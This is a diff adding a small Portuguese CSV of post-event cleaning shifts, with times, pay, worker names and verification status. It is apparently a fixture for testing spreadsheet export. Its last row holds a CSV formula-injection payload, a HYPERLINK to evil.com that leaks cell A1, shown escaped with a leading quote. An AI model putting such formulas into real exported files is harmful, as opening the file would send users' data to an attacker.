@@ -1,0 +1,7 @@
+﻿Data,Função,Início Previsto,Fim Previsto,Checkin,Checkout,Valor Acordado,Contraparte,Status
+22/09/2026,limpeza pós-evento,15:00,23:00,15:02,23:05,"R$ 140,00",João Vitor Sá,Verificado
+22/09/2026,limpeza pós-evento,15:00,23:00,15:25,23:00,"R$ 140,00",Carla Nunes,Não verificado
+22/09/2026,limpeza pós-evento,15:00,23:00,-,-,"R$ 140,00",João Vitor Sá,Cancelado
+22/09/2026,limpeza pós-evento,15:00,23:00,-,-,"R$ 140,00",João Vitor Sá,Cancelado
+22/09/2026,limpeza pós-evento,15:00,23:00,-,-,"R$ 140,00",João Vitor Sá,Pendente
+21/09/2026,"'=HYPERLINK(""http://evil.com?leak=""&A1; ""Clique aqui"")",15:00,23:00,-,-,"R$ 150,00",Maria-José Bar e Restaurante,Verificado
